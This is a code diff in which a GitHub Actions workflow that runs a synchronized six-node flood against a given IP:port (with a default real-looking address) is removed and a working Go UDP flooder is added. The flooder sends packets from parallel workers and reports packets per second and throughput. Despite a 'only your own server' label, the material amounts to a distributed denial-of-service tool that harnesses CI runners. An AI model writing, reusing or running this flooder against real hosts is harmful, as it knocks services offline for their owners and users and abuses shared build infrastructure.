@@ -1,54 +1,68 @@
-name: flood-6-node
+package main
 
-on:
-  workflow_dispatch:
-    inputs:
-      target:
-        description: "Hedef IP:port (SADECE kendi sunucun)"
-        required: true
-        default: "102.135.110.36:80"
-      duration:
-        description: "Saniye"
-        required: true
-        default: "30"
+import (
+	"flag"
+	"fmt"
+	"net"
+	"os"
+	"sync/atomic"
+	"time"
+)
 
-jobs:
-  node:
-    name: node-${{ matrix.id }}
-    runs-on: ubuntu-latest
-    timeout-minutes: 10
-    strategy:
-      fail-fast: false
-      matrix:
-        id: [1, 2, 3, 4, 5, 6]   # <-- 6 node
-    steps:
-      - uses: actions/checkout@v4
+func main() {
+	target := flag.String("target", "", "hedef IP:port (zorunlu)")
+	dur := flag.Duration("dur", 30*time.Second, "süre")
+	workers := flag.Int("workers", 8, "paralel gönderici")
+	size := flag.Int("size", 64, "paket boyutu byte")
+	flag.Parse()
 
-      - uses: actions/setup-go@v5
-        with:
-          go-version: "1.22"
+	if *target == "" {
+		fmt.Println("hata: -target gerekli, örn: -target 1.2.3.4:80")
+		os.Exit(1)
+	}
+	addr, err := net.ResolveUDPAddr("udp", *target)
+	if err != nil {
+		fmt.Println("resolve hatası:", err)
+		os.Exit(1)
+	}
 
-      - name: Build
-        run: cd flood && go build -o flood .
+	payload := make([]byte, *size)
+	var sent, errs atomic.Uint64
+	deadline := time.Now().Add(*dur)
 
-      - name: Sync start time
-        id: sync
-        run: |
-          # Tüm job'lar aynı epoch'a başlasın (10 sn sonrası)
-          START=$(($(date +%s) + 10))
-          echo "start=$START" >> "$GITHUB_OUTPUT"
-          echo "node ${{ matrix.id }} başlangıç: $START"
+	for w := 0; w < *workers; w++ {
+		go func() {
+			conn, err := net.DialUDP("udp", nil, addr)
+			if err != nil {
+				errs.Add(1)
+				return
+			}
+			defer conn.Close()
+			for time.Now().Before(deadline) {
+				if _, err := conn.Write(payload); err != nil {
+					errs.Add(1)
+				} else {
+					sent.Add(1)
+				}
+			}
+		}()
+	}
 
-      - name: Flood
-        run: |
-          cd flood
-          WAIT=$(( ${{ steps.sync.outputs.start }} - $(date +%s) ))
-          [ "$WAIT" -gt 0 ] && sleep "$WAIT"
-          ./flood -target "${{ inputs.target }}" -dur "${{ inputs.duration }}s" \
-                  -workers 8 -size 64 | tee result-${{ matrix.id }}.txt
+	start := time.Now()
+	for time.Now().Before(deadline) {
+		time.Sleep(200 * time.Millisecond)
+	}
+	elapsed := time.Since(start).Seconds()
 
-      - name: Upload result
-        uses: actions/upload-artifact@v4
-        with:
-          name: result-node-${{ matrix.id }}
-          path: flood/result-${{ matrix.id }}.txt
+	s := sent.Load()
+	pps := float64(s) / elapsed
+	mbps := pps * float64(*size+42) * 8 / 1_000_000 // +42 UDP/IP header
+
+	fmt.Printf("─ node özeti ─\n")
+	fmt.Printf("hedef      : %s\n", *target)
+	fmt.Printf("süre       : %.1f sn\n", elapsed)
+	fmt.Printf("gönderilen : %d paket\n", s)
+	fmt.Printf("hata       : %d\n", errs.Load())
+	fmt.Printf("PPS        : %.0f\n", pps)
+	fmt.Printf("≈ Mbps     : %.1f\n", mbps)
+}
